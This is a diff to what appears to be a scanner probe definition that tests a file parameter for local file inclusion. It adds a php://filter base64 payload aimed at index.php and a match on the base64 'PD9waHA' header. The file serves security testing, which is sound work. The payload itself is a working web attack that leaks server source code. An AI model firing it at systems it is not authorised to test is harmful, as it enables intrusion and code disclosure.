@@ -10,11 +10,13 @@ endpoint_archetype: file_parameter
 probe:
   type: http
   method: GET
-  mutate: {}
+  mutate:
+    query.{param}: "php://filter/convert.base64-encode/resource=index.php"
 oracle:
-  type: content_similarity
+  type: content_match
   expect: "a base64 blob that decodes to a PHP source header"
   control: "the benign baseline does not carry the same blob"
+  pattern: 'PD9waHA'
 controls:
   - "only convert.base64-encode is used, so the read is printable"
   - "the target is the application's own script, not /etc/passwd"
@@ -29,4 +31,5 @@ references:
   - "https://hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
   - "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/File%20Inclusion"
   - "https://cwe.mitre.org/data/definitions/98.html"
-tier: draft
+lab_fixture: labs/techniques/fixtures/lfi-wrapper-read.json
+tier: tested
